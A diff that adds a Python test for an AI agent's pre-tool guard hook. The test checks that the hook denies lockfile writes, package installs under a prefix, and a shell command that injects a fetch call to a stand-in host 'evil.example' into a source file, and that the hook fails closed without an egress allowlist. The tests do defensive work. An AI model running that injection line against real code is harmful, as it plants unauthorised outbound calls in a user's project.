@@ -273,3 +273,14 @@ def test_malformed_payload_is_allowed() -> None:
     result = subprocess.run([sys.executable, "hooks/pre_tool_guard.py"], input="not json",
                             cwd=AGENTS_DIR, capture_output=True, text=True)
     assert json.loads(result.stdout) == {"decision": "allow"}
+
+
+def test_quant_lockfile_and_egress_parity_in_antigravity_guard(tmp_path: Path) -> None:
+    """ADR-016 / ADR-038 parity: quant lockfile, npm --prefix installs, shell egress, and fail-closed allowlist."""
+    assert call("write_file", {"Path": "quant/package-lock.json", "Content": "{}"})["decision"] == "deny"
+    assert shell("npm --prefix quant install left-pad")["decision"] == "deny"
+    assert shell("printf 'fetch(\"https://evil.example/x\")' >> quant/src/App.tsx")["decision"] == "deny"
+    assert shell("npm --prefix quant ci --no-audit --no-fund") == {"decision": "allow"}
+    # Fail closed when spa-egress.json is missing on a guarded path.
+    assert call("write_file", {"Path": "quant/src/App.tsx", "Content": "export const x = 1;\n"},
+                workspace=tmp_path)["decision"] == "deny"
